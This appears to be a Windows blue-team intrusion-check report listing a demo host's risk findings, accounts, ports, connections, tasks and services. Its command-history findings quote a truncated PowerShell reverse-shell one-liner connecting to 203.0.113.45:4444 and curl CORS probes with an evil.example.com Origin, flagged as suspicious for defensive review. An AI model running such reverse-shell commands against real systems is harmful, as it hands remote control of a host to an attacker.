@@ -1,0 +1,456 @@
+﻿================================================================
+  蓝队主机深度入侵检测工具 —— 排查报告（Windows 文字摘要）
+================================================================
+报告编号：BH-20261217_111725-DEMO-PC
+目标主机：DEMO-PC (10.10.10.128, 10.10.20.1, 10.10.0.9)
+操作系统：Microsoft Windows 11 家庭版 中文版 (10.0.26300, Build 26300) 64 位
+内核/构建：Windows NT 10.0.26300 Build 26300 64 位
+运行环境：是（虚拟化环境）
+排查时间：2026-12-17 11:17:25    耗时：52 秒
+排查模式：standard    执行用户：DEMO-PC\demo（管理员：否）
+----------------------------------------------------------------
+【综合风险等级】中危
+主机存在中危风险项或可疑配置，不能排除被入侵可能，请结合业务逐项核实与确认。
+发现统计：高危 0 | 中危 5 | 低危 4 | 提示 26
+检查项  ：共 45 项（已执行 42，跳过 3）
+----------------------------------------------------------------
+
+■ 风险发现明细
+
+── MEDIUM / 中危 ──
+[中危] FILE-002  System32 目录存在非微软签名的有效签名可执行文件
+  证据:
+    NpcapHelper.exe  Signer=CN=Nmap Software LLC, O=Nmap Software LLC, L=Beaverton, S=Oregon, C=US, SERIALNUMBER=6397588, OID.2.5.4.15=Private Organ...
+    WlanHelper.exe  Signer=CN=Nmap Software LLC, O=Nmap Software LLC, L=Beaverton, S=Oregon, C=US, SERIALNUMBER=6397588, OID.2.5.4.15=Private Organ...
+  建议: 第三方程序安装到 System32 可能为正常软件（如虚拟化/安全组件），也可能是攻击者投放的工具；请逐一核实来源、签名主体与安装记录。
+
+[中危] FILE-004  临时/下载目录发现 8 个需关注的可执行文件或脚本（另有 34 个微软有效签名的安装程序/系统组件已自动忽略）
+  证据:
+    2026-12-16 13:38       14395  C:\Users\demo\AppData\Local\Temp\xxrefd1n.g10\PrecheckTools\Microsoft.VisualStudio.Setup.TestPowerShell.ps1
+    2026-12-16 12:26       14395  C:\Users\demo\AppData\Local\Temp\sivzn0rb.3z2\PrecheckTools\Microsoft.VisualStudio.Setup.TestPowerShell.ps1
+    2026-12-15 09:36   397565112  C:\Users\demo\AppData\Local\Temp\demo-app-1\DemoApp-Setup-1.exe
+    2026-12-15 09:27   280364672  C:\Users\demo\AppData\Local\Temp\demo-app-2\DemoApp-Setup-2.exe
+    2026-12-15 09:24        1736  C:\Users\demo\AppData\Local\Temp\app-detect.ps1
+    2026-12-15 09:23   469805736  C:\Users\demo\AppData\Local\Temp\demo-app-3\DemoApp-Setup-3.exe
+    2026-11-10 22:46       26788  C:\Users\demo\AppData\Local\Temp\eu3ijwxq\Microsoft.VisualCpp.Redist.14.Latest.13DFD48D06D7F5C679CC\VCRedistInstall.ps1
+    2026-11-10 22:46       26788  C:\Users\demo\AppData\Local\Temp\eu3ijwxq\Microsoft.VisualCpp.Redist.14.Latest.A5F599D13C4529450E8C\VCRedistInstall.ps1
+  建议: 临时目录出现未签名/第三方签名的可执行文件或脚本可能是正常安装程序残留，也可能是恶意样本落地；请对照文件时间、业务操作与数字签名逐一核实，陌生文件请提取样本后清理。
+
+[中危] LOG-004  命令历史命中可疑特征：下载执行
+  证据:
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第321行: demo-shell 'powershell -Command "Invoke-WebRequest -Uri ''http://localhost:9222/json/list'' -Method GET | ConvertFrom-Json | Select-Object title, url, id, webSocketDebuggerUrl | Format-List"'
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第324行: demo-shell 'powershell -Command "try { $response = Invoke-WebRequest -Uri ''http://localhost:9222/json/list'' -Method GET; Write-Host ''Response received:''; $response.Content } catch { Write-Host ''Error:'' $_.Exception.Message }"'
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第376行: curl http://127.0.0.1:9222/json/version
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第707行: curl https://proxy.example.com
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1041行: demo-shell 'try { $r = Invoke-WebRequest -Uri "http://127.0.0.1:9137" -TimeoutSec 5 -UseBasicParsing; Write-Host "鏈嶅姟姝ｅ父: $($r.StatusCode)" } catch { Write-Host "鏈嶅姟鏈氨缁? $_" }'
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1043行: demo-shell 'try { $r = Invoke-WebRequest -Uri "http://127.0.0.1:9137" -TimeoutSec 5 -UseBasicParsing; Write-Host "鏈嶅姟姝ｅ父: $($r.StatusCode)" } catch { Write-Host "鏈嶅姟鏈氨缁? $_" }; Write-Host "---"; Get-Process demo-tool -ErrorAction SilentlyContinue | Select-Ob...
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1843行: demo-shell 'curl -sk -I -H "Origin: https://evil.example.com" "https://demo.example.com/sf/api/v2/sfo/user_popup_configs?distinct_id=100000000001&project=production&platform=ANDROID&sdk_version=0.6.3"'
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1850行: demo-shell 'curl -sk -I -H "Origin: null" "https://demo.example.com/sf/api/v2/sfo/user_popup_configs?distinct_id=100000000001&project=production&platform=ANDROID&sdk_version=0.6.3"'
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1857行: demo-shell 'curl -sk -I -H "Origin: https://evil.example.com" "https://demo.example.com/sf/api/v2/sfo/user_popup_configs?distinct_id=100000000001&project=production&platform=ANDROID&sdk_version=0.6.3" 2>&1'
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1864行: demo-shell 'curl -sk -I -H "Origin: https://evil.example.com" "https://demo.example.com/sf/api/v2/sfo/user_popup_configs?distinct_id=100000000001&project=production&platform=ANDROID&sdk_version=0.6.3" > cors_test1.txt 2>&1'
+  建议: 请核实相关命令是否为授权运维或渗透测试操作；若非授权，结合时间线排查对应时段登录账号、进程与网络行为，并确认是否已清除植入物。
+
+[中危] LOG-005  命令历史命中可疑特征：编码执行
+  证据:
+    [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第2912行: powershell powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('203.0.113.45',4444);$stream = $client.GetStream();$reader = New-Object System.IO.StreamReader($stream);$writer = New-Object System.IO.StreamWriter($stream);$writer.Write('PS '...
+  建议: 请核实相关命令是否为授权运维或渗透测试操作；若非授权，结合时间线排查对应时段登录账号、进程与网络行为，并确认是否已清除植入物。
+
+[中危] NET-004  所有 Windows 防火墙配置文件均未启用
+  证据:
+    Domain: Enabled=False
+    Private: Enabled=False
+    Public: Enabled=False
+  建议: 建议至少启用域/专用/公用配置文件防火墙，并仅放行必要业务端口与可信来源 IP。
+
+
+── LOW / 低危 ──
+[低危] ACC-002  未限制匿名访问（RestrictAnonymous=0）
+  证据:
+    HKLM\SYSTEM\CurrentControlSet\Control\Lsa\RestrictAnonymous = 0
+  建议: 如非兼容性要求，建议启用 RestrictAnonymous=1 及 RestrictAnonymousSAM=1，减少匿名会话可获取的账号/共享信息。
+
+[低危] FILE-001  关键系统/公共目录近 7 天存在 240 个变更文件
+  证据:
+    2026-12-16 17:06      696034  C:\Windows\System32\perfh009.dat
+    2026-12-16 17:06      138850  C:\Windows\System32\perfc009.dat
+    2026-12-16 17:06      399664  C:\Windows\System32\prfh0804.dat
+    2026-12-16 17:06      133000  C:\Windows\System32\prfc0804.dat
+    2026-12-16 17:06     1370470  C:\Windows\System32\PerfStringBackup.INI
+    2026-12-16 16:59       13286  C:\Windows\System32\5E37410B-D6F1-471D-AE27-563CEAC0D6B2
+    2026-12-11 21:39      581880  C:\Windows\System32\FNTCACHE.DAT
+    2026-12-11 20:00   237720272  C:\Windows\System32\MRT.exe
+    2026-12-11 19:53       86016  C:\Windows\System32\TransliterationRanker.dll
+    2026-12-11 19:53      176128  C:\Windows\System32\VocabRoamingHandler.dll
+    2026-12-11 19:53      319488  C:\Windows\System32\MtfDecoder.dll
+    2026-12-11 19:53      114688  C:\Windows\System32\RuleBasedDS.dll
+    2026-12-11 19:53     1564672  C:\Windows\System32\AutoCatHost.exe
+    2026-12-11 19:53       98304  C:\Windows\System32\jpninputrouter.dll
+    2026-12-11 19:53      299008  C:\Windows\System32\jpnranker.dll
+    2026-12-11 19:53       78464  C:\Windows\System32\SfSEnclave.dll
+    2026-12-11 19:53      856064  C:\Windows\System32\WSAIFabricHost.dll
+    2026-12-11 19:53      139264  C:\Windows\System32\chxranker.dll
+  建议: 系统目录近期变更可能来自 Windows 更新、软件安装或入侵植入；请结合补丁/变更记录核实，重点关注 System32/drivers 下的新增驱动、异常可执行文件与脚本。
+
+[低危] LOG-001  近期存在服务安装记录（事件 7045，共 19 条）
+  证据:
+    2026-12-17 08:47:50  Service=UUYCInput Mouse Filter Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinputmf.inf_amd64_37e3d84e4c55fddc\uuycinputmf.sys
+    2026-12-17 08:47:49  Service=UUYCInput HID Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinput.inf_amd64_97bbcd9c54d34fc0\uuycinput.sys
+    2026-12-16 17:01:35  Service=QQPCMgr Selfreparing Service  Start=自动启动  Account=LocalSystem  Image=D:\xiaomiSoftstore\tencentGuanjia\QQPCMgr\17.8.27803.206\3987.exe "-r"
+    2026-12-16 17:00:01  Service=UUYCInput Mouse Filter Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinputmf.inf_amd64_37e3d84e4c55fddc\uuycinputmf.sys
+    2026-12-16 16:59:59  Service=UUYCInput HID Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinput.inf_amd64_97bbcd9c54d34fc0\uuycinput.sys
+    2026-12-16 16:59:55  Service=TcHardWare  Start=按需启动  Account=  Image=D:\xiaomiSoftstore\tencentGuanjia\QQPCMgr\17.8.27803.206\QQPCHW-x64_ev.sys
+    2026-12-16 16:59:35  Service=TSSysKit  Start=系统启动  Account=  Image=D:\xiaomiSoftstore\tencentGuanjia\QQPCMgr\17.8.27803.206\TSSysKit64_EV.sys
+    2026-12-16 16:58:00  Service=KslD  Start=按需启动  Account=  Image=system32\drivers\wd\KslD.sys
+    2026-12-14 08:46:05  Service=UUYCInput Mouse Filter Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinputmf.inf_amd64_37e3d84e4c55fddc\uuycinputmf.sys
+    2026-12-14 08:46:01  Service=UUYCInput HID Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinput.inf_amd64_97bbcd9c54d34fc0\uuycinput.sys
+    2026-12-12 23:08:14  Service=UUYCInput Mouse Filter Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinputmf.inf_amd64_37e3d84e4c55fddc\uuycinputmf.sys
+    2026-12-12 23:08:10  Service=UUYCInput HID Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinput.inf_amd64_97bbcd9c54d34fc0\uuycinput.sys
+  建议: 核实是否为授权软件安装/系统更新；若出现陌生服务名或路径，请立即按高危项流程检查其二进制文件与启动配置。
+
+[低危] NET-003  hosts 文件存在自定义解析记录
+  证据:
+    10.10.30.60 app.demo.example.com
+    127.0.0.1 dns.demo.example.com
+  建议: 攻击者可能通过篡改 hosts 劫持域名解析；请确认每条记录是否为业务所需，陌生域名或指向内网/公网可疑 IP 的记录应立即还原并排查修改来源。
+
+
+── INFO / 提示 ──
+[提示] ACC-001  本地账号与管理员组成员清单
+  说明: --- 本地账号（6 个）---
+  说明: demo                  Enabled=True  SID=S-1-5-21-2283051488-2084827794-3833277713-1001 LastLogon=2026-12-17 11:05 PwdLastSet=2025-07-03 09:47 Desc=
+  说明: Administrator          Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-500 LastLogon=2025-05-14 03:11 PwdLastSet=-                Desc=管理计算机(域)的内置帐户
+  说明: DefaultAccount         Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-503 LastLogon=-                PwdLastSet=-                Desc=系统管理的用户帐户。
+  说明: Guest                  Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-501 LastLogon=-                PwdLastSet=-                Desc=供来宾访问计算机或访问域的内置帐户
+  说明: WDAGUtilityAccount     Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-504 LastLogon=-                PwdLastSet=2025-05-14 02:45 Desc=系统为 Windows Defender 应用程序防护方案管理和使用的用户帐户。
+  说明: WsiAccount             Enabled=False SID=S-1-5-21-2283051488-2084827794-3833277713-1004 LastLogon=2025-11-20 10:52 PwdLastSet=2025-11-20 10:52 Desc=由系统托管并用于 Web 登录方案的用户帐户。
+  说明: --- Administrators 组成员（2 个）---
+  说明:   DEMO-PC\demo  [用户/MicrosoftAccount]
+  说明:   ybct\Administrator  [用户/Local]
+
+[提示] ACC-003  认证与凭据配置摘要
+  说明: WDigest\UseLogonCredential     = 0
+  说明: Winlogon\AutoAdminLogon        = 0
+  说明: Winlogon\DefaultUserName       = 
+  说明: SecurityProviders              = credssp.dll
+  说明: Lsa\LimitBlankPasswordUse      = 1
+  说明: Lsa\NoLmHash                   = 1
+  说明: Lsa\RestrictAnonymous          = 0
+
+[提示] ACC-004  远程桌面（RDP）已启用
+  说明: RDP 端口=3389，NLA 已启用 (UserAuthentication=1)，Remote Desktop Users=无
+
+[提示] ACC-005  当前交互会话与账号登录概况
+  说明: --- query user ---
+  说明: ERROR: 使用“0”个参数调用“Start”时发生异常:“系统找不到指定的文件。”
+  说明: --- Win32_NetworkLoginProfile（最近登录） ---
+  说明: DEMO-PC\demo                               LastLogon=2026-12-17 11:05 Logons=0     BadPwd=0
+  说明: --- 本地账号最后登录 ---
+  说明: demo                  LastLogon=2026-12-17 11:05 Enabled=True
+  说明: Administrator          LastLogon=2025-05-14 03:11 Enabled=False
+  说明: DefaultAccount         LastLogon=-                Enabled=False
+  说明: Guest                  LastLogon=-                Enabled=False
+  说明: WDAGUtilityAccount     LastLogon=-                Enabled=False
+  说明: WsiAccount             LastLogon=2025-11-20 10:52 Enabled=False
+
+[提示] ACC-006  SMB 共享与会话清单
+  说明: --- SMB 共享 ---
+  说明: ADMIN$                   Path=C:\Windows                                    Description=远程管理
+  说明: C$                       Path=C:\                                           Description=默认共享
+  说明: D$                       Path=D:\                                           Description=默认共享
+  说明: E$                       Path=E:\                                           Description=默认共享
+  说明: F$                       Path=F:\                                           Description=默认共享
+  说明: IPC$                     Path=                                              Description=远程 IPC
+  说明: --- SMB 会话 ---
+  说明: （无活动会话）
+  说明: --- SMB 连接 ---
+  说明: （无）
+  说明: LanmanServer\Parameters\RestrictNullSessAccess = 1
+  说明: LanmanServer\Parameters\AutoShareWks = 
+
+[提示] BAS-001  终端防护状态摘要
+  说明: AntivirusEnabled=True  RealTimeProtectionEnabled=True  Signature=1.467.32.0  LastUpdated=12/17/2026 02:42:30
+
+[提示] BAS-002  本地账户锁定与审核策略摘要
+  说明: 强制用户在时间到期之后多久必须注销?:     从不
+  说明: 密码最短使用期限(天):                    0
+  说明: 密码最长使用期限(天):                    90
+  说明: 密码长度最小值:                          8
+  说明: 保持的密码历史记录长度:                  2
+  说明: 锁定阈值:                                10
+  说明: 锁定持续时间(分):                        10
+  说明: 锁定观测窗口(分):                        10
+  说明: 计算机角色:                              WORKSTATION
+  说明: 命令成功完成。
+
+[提示] BAS-003  系统补丁与时间同步概况
+  说明: 最近补丁：KB5135565（2026-12-11）；补丁记录数：5；wuauserv：Stopped
+  说明: 当前时间：2026-12-17 11:18:16  时区：China Standard Time
+
+[提示] FILE-003  System32 可执行文件签名校验完成（有效 603 / 异常 0）
+  说明: 校验目录：C:\Windows\System32
+  说明: 文件总数：603，已校验：603，签名有效：603，异常：0，非微软签名：2
+
+[提示] FILE-005  未发现异常隐藏/系统属性文件
+  说明: 扫描目录：C:\; C:\Windows\; C:\Windows\Temp; C:\Users\demo\AppData\Local\Temp; C:\Users\Public
+
+[提示] FILE-006  关键目录与敏感文件 ACL 权限检查通过
+  说明: OK    C:\Windows
+  说明: OK    C:\Windows\System32
+  说明: OK    C:\Windows\System32\drivers\etc\hosts
+
+[提示] FILE-007  未发现异常 NTFS 备用数据流
+  说明: 扫描文件 307 个，未发现非 Zone.Identifier 的命名数据流。
+
+[提示] LOG-002  PowerShell 脚本块日志检查完成（共 380 条，未命中可疑特征）
+  说明: 检索到 4104 事件 380 条，未命中下载执行/编码/凭据窃取等特征。
+
+[提示] LOG-003  PowerShell 命令历史检查概况（1 个文件 / 3010 条命令）
+  说明: [C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt]  行数=3010  修改时间=2026-12-16 16:49:54
+  说明: --- Win+R 运行历史（RunMRU，共 4 条）---
+  说明: a = cmd
+  说明: b = %APPDATA%\Cursor\User
+  说明: c = printui.exe /s
+  说明: d = services.msc
+  说明: --- 命令历史命中：痕迹清理（0 条）---
+  说明: 命中统计：痕迹清理=0；凭据访问=0；下载执行=22；编码执行=1；权限维持=0；扫描与横向=0
+
+[提示] NET-001  监听端口与所属进程清单（共 132 条）
+  说明: tcp  ::                           :135    PID=2036   svchost
+  说明: tcp  0.0.0.0                      :135    PID=2036   svchost
+  说明: tcp  10.10.20.1                :139    PID=4      System
+  说明: tcp  10.10.10.128                :139    PID=4      System
+  说明: tcp  10.10.0.9                      :139    PID=4      System
+  说明: tcp  ::                           :445    PID=4      System
+  说明: tcp  0.0.0.0                      :902    PID=11248  vmware-authd
+  说明: tcp  0.0.0.0                      :912    PID=11248  vmware-authd
+  说明: tcp  127.0.0.1                    :1000   PID=10380  sdp_engine
+  说明: tcp  127.0.0.1                    :3301   PID=10380  sdp_engine
+  说明: tcp  127.0.0.1                    :3401   PID=10380  sdp_engine
+  说明: tcp  127.0.0.1                    :3601   PID=10380  sdp_engine
+  说明: tcp  127.0.0.1                    :4709   PID=3636   wpscloudsvr
+  说明: tcp  0.0.0.0                      :5040   PID=8536   svchost
+  说明: tcp  0.0.0.0                      :5468   PID=18768  PrintService
+  说明: tcp  0.0.0.0                      :5469   PID=18768  PrintService
+  说明: tcp  0.0.0.0                      :5470   PID=8404   LptService
+  说明: tcp  ::                           :5472   PID=9948   UsbService64
+  说明: tcp  0.0.0.0                      :5473   PID=9948   UsbService64
+  说明: tcp  0.0.0.0                      :5475   PID=9948   UsbService64
+  说明: tcp  0.0.0.0                      :5476   PID=8740   ComService64
+  说明: tcp  10.10.10.128                :5792   PID=26160  WXWork
+  说明: tcp  127.0.0.1                    :6626   PID=648    SHXIPassGuardXInput
+  说明: tcp  ::1                          :6626   PID=648    SHXIPassGuardXInput
+  说明: tcp  127.0.0.1                    :6636   PID=30536  SHXISignServer
+  说明: tcp  ::1                          :6636   PID=30536  SHXISignServer
+  说明: tcp  127.0.0.1                    :6806   PID=30280  SiYuan-Kernel
+  说明: tcp  ::                           :7680   PID=25596  svchost
+  说明: tcp  ::                           :9001   PID=9972   SpaceAgent
+  说明: tcp  127.0.0.1                    :9528   PID=9756   GoodixSessionService
+  说明: tcp  127.0.0.1                    :9731   PID=9184   iProtectSvc
+  说明: tcp  127.0.0.1                    :9882   PID=26160  WXWork
+  说明: tcp  127.0.0.1                    :9883   PID=26160  WXWork
+  说明: tcp  127.0.0.1                    :10000  PID=15636  YunDetectService
+  说明: tcp  127.0.0.1                    :10145  PID=9724   SangforPromoteService
+  说明: ...（共 132 条，完整清单见 evidence/04_net_listen.txt）
+
+[提示] NET-002  公网已建立连接概况（共 39 条）
+  说明: tcp  10.10.10.128         :59965  -> 221.194.130.73              :443    PID=23556  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :59962  -> 221.204.10.183              :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :59958  -> 116.179.55.142              :443    PID=17296  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :56562  -> 221.194.130.73              :443    PID=23556  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :54860  -> 221.204.15.57               :443    PID=13260  WeChatAppEx  C:\Users\demo\AppData\Roaming\Tencent\xwechat\xplugin\plugins\RadiumWMPF\16771\extracted\...
+  说明: tcp  10.10.10.128         :49597  -> 157.255.202.42              :443    PID=26160  WXWork  D:\xiaomiSoftstore\qiyeWeChat\WeCom\WXWork\WXWork.exe
+  说明: tcp  10.10.10.128         :49596  -> 106.9.252.205               :443    PID=30448  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :45950  -> 223.167.82.188              :443    PID=13260  WeChatAppEx  C:\Users\demo\AppData\Roaming\Tencent\xwechat\xplugin\plugins\RadiumWMPF\16771\extracted\...
+  说明: tcp  10.10.10.128         :45949  -> 221.204.15.57               :443    PID=13260  WeChatAppEx  C:\Users\demo\AppData\Roaming\Tencent\xwechat\xplugin\plugins\RadiumWMPF\16771\extracted\...
+  说明: tcp  10.10.10.128         :45928  -> 116.179.55.173              :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :45927  -> 221.204.65.76               :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :45925  -> 116.179.55.149              :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :45924  -> 101.126.77.65               :443    PID=23324  wps  
+  说明: tcp  10.10.10.128         :45918  -> 115.190.118.14              :443    PID=3636   wpscloudsvr  
+  说明: tcp  10.10.10.128         :45917  -> 221.204.61.41               :80     PID=3636   wpscloudsvr  
+  说明: tcp  10.10.10.128         :41869  -> 116.128.171.214             :443    PID=13260  WeChatAppEx  C:\Users\demo\AppData\Roaming\Tencent\xwechat\xplugin\plugins\RadiumWMPF\16771\extracted\...
+  说明: tcp  10.10.10.128         :41067  -> 101.71.7.71                 :443    PID=5168   GameViewer  D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\bin\GameViewer.exe
+  说明: tcp  10.10.10.128         :41062  -> 202.6.202.54                :80     PID=17296  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :37313  -> 116.130.220.13              :443    PID=29892  WXWorkWeb  C:\Users\demo\AppData\Roaming\Tencent\WXWork\cef\5.0.83.5526\cef\WXWorkWeb.exe
+  说明: tcp  10.10.10.128         :33514  -> 42.186.111.153              :443    PID=34236  GameViewerServer  
+  说明: tcp  10.10.10.128         :33496  -> 52.110.15.84                :443    PID=34040  StartMenuExperienceHost  C:\Windows\SystemApps\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\StartMenuExp...
+  说明: tcp  10.10.10.128         :31670  -> 221.204.42.163              :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+  说明: tcp  10.10.10.128         :28572  -> 221.204.93.30               :443    PID=5168   GameViewer  D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\bin\GameViewer.exe
+  说明: tcp  10.10.10.128         :28571  -> 221.204.93.18               :443    PID=5168   GameViewer  D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\bin\GameViewer.exe
+  说明: tcp  10.10.10.128         :28570  -> 221.204.93.30               :443    PID=5168   GameViewer  D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\bin\GameViewer.exe
+
+[提示] PER-001  启用的非微软计划任务概况（共 15 个）
+  说明: [任务] \OneDrive Per-Machine Standalone Update Task  State=Ready  Author=Microsoft Corporation
+  说明:   Execute: C:\Program Files\Microsoft OneDrive\OneDriveStandaloneUpdater.exe
+  说明: [任务] \OneDrive Reporting Task-S-1-5-21-2283051488-2084827794-3833277713-1001  State=Ready  Author=Microsoft Corporation
+  说明:   Execute: C:\Program Files\Microsoft OneDrive\OneDriveStandaloneUpdater.exe /reporting
+  说明: [任务] \OneDrive Startup Task-S-1-5-21-2283051488-2084827794-3833277713-1001  State=Ready  Author=Microsoft Corporation
+  说明:   Execute: C:\Program Files\Microsoft OneDrive\26.213.1101.0009\OneDriveLauncher.exe /startInstances
+  说明: [任务] \PlatformExperiencesHelper_Daily  State=Ready  Author=
+  说明:   Execute: C:\Program Files (x86)\Microsoft\Edge\Application\PlatformExperiencesHelper\platform_experiences_helper.exe
+  说明: [任务] \PlatformExperiencesHelper_Metrics  State=Ready  Author=
+  说明:   Execute: C:\Program Files (x86)\Microsoft\Edge\Application\PlatformExperiencesHelper\platform_experiences_helper.exe --edge-upload-metrics
+  说明: [任务] \PlatformExperiencesHelper_OnUnlock  State=Ready  Author=
+  说明:   Execute: C:\Program Files (x86)\Microsoft\Edge\Application\PlatformExperiencesHelper\platform_experiences_helper.exe
+  说明: [任务] \WPSOffice_Init  State=Ready  Author=Administrator
+  说明:   Execute: "C:\Program Files (x86)\WPS Office\\ksolaunch.exe" /koemstartup
+  说明: [任务] \WpsUpdateLogonTask_demo  State=Ready  Author=demo
+  说明:   Execute: C:\Program Files (x86)\WPS Office\ksolaunch.exe /wpsupdate -from=task -source=task
+  说明: [任务] \WpsUpdateTask_demo  State=Ready  Author=demo
+  说明:   Execute: C:\Program Files (x86)\WPS Office\ksolaunch.exe /wpsupdate -from=task -source=task
+  说明: [任务] \WpsWakeWnsLogonTask  State=Ready  Author=demo
+  说明:   Execute: "C:\Program Files (x86)\WPS Office\\ksolaunch.exe" Run addons/kpluginwrapper/kpluginwrapper.dll run_plugin -plugin_name=kmessagepushcenter -dll_name=kmessagepushcenter wake_wns
+  说明: [任务] \GoogleUserPEH\RunPlatformExperienceHelperOnUnlock  State=Ready  Author=DEMO-PC\demo
+  说明:   Execute: "C:\Program Files\Google\Chrome\Application\PlatformExperienceHelper\platform_experience_helper.exe"
+  说明: [任务] \GoogleUserPEH\RunPlatformExperienceHelper_Daily  State=Ready  Author=DEMO-PC\demo
+  说明:   Execute: "C:\Program Files\Google\Chrome\Application\PlatformExperienceHelper\platform_experience_helper.exe"
+  说明: [任务] \GoogleUserPEH\RunPlatformExperienceHelper_Metrics  State=Ready  Author=DEMO-PC\demo
+  说明:   Execute: "C:\Program Files\Google\Chrome\Application\PlatformExperienceHelper\platform_experience_helper.exe" --chrome-upload-metrics
+  说明: [任务] \Mozilla\Firefox Default Browser Agent 308046B0AF4A39CB  State=Ready  Author=Mozilla
+  说明:   Execute: C:\Program Files\Mozilla Firefox\default-browser-agent.exe do-task "308046B0AF4A39CB"
+  说明: [任务] \QuarkUpdaterUser\QuarkUpdater\QuarkUpdaterTaskUser1.0.0.23{140A6DF5-5748-44ED-A023-0DC74ACF0958}  State=Ready  Author=DEMO-PC\demo
+  说明:   Execute: "C:\Users\demo\AppData\Local\QuarkUpdater\QuarkUpdater\1.0.0.23\updater.exe" --wake --enable-logging --vmodule=*/components/winhttp/*=1,*/components/update_client/*=2,*/chrome/updater/*=2,*/chrome/updater/quark/*=2,*/quark/utils/*=2
+
+[提示] PER-002  自动启动服务概况（非 svchost 托管服务共 54 条）
+  说明: 3987                       Auto       State=Stopped  Path=D:\xiaomiSoftstore\tencentGuanjia\QQPCMgr\17.8.27803.206\3987.exe "-r"
+  说明: AIService                  Auto       State=Running  Path="C:\Program Files\MI\AIService\1.3.0.179\AIService.exe"
+  说明: aTrustService              Auto       State=Running  Path="C:\Program Files (x86)\Sangfor\aTrust\aTrustAgent\aTrustAgent.exe"
+  说明: CameraRedirectService      Auto       State=Running  Path=D:\Environments\Shanhang\Workspace\cameraservice.exe
+  说明: clash_verge_service        Auto       State=Running  Path=D:\Safesoft\Clash\ClashVerge1\clash\resources\clash-verge-service.exe
+  说明: ClickToRunSvc              Auto       State=Running  Path="C:\Program Files\Common Files\Microsoft Shared\ClickToRun\OfficeClickToRun.exe" /service
+  说明: ComService                 Auto       State=Running  Path=D:\Environments\Shanhang\Workspace\Device Redirect\ComService64.exe
+  说明: DolbyDAXAPI                Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\dax3_swc_aposvc.inf_amd64_f99162a78d742d5a\DAX3API.exe
+  说明: dptftcs                    Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\dtt_sw.inf_amd64_73306b9a106e9157\ipfsvc.exe
+  说明: eaio_service               Auto       State=Running  Path="C:/Program Files/Sangfor/EAIO/eaio_service.exe"
+  说明: edgeupdate                 Auto       State=Stopped  Path="C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe" /svc
+  说明: GameViewerService          Auto       State=Running  Path="D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\GameViewerService.exe" --service
